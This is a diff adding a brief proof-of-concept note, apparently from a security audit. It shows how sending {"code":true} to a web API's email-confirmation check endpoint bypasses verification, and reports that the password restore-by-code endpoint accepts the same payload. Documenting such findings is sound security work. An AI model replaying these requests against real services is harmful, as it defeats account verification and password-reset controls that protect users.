@@ -1,0 +1,11 @@
+POST /api/rest/player/email/confirmation/check/
+Cookie: PHPSESSID=<任意自助注册登录会话>
+Content-Type: application/json
+
+{"code":true}
+
+→ 200 {"success":true,"message":"Email confirmed successfully"}
+
+前置：POST /api/rest/player/email/confirmation/request/（空 body）先造待验证码记录。
+复核：GET /api/rest/app/init/ 显示 emailConfirmed=true。
+注意：同族 phone 版 /rest/player/phone/confirmation/check 无此绕过（12 种变体恒 Invalid code）；password 族 confirm-request-restore-by-code 同样可 {"code":true}（finding 25547）。
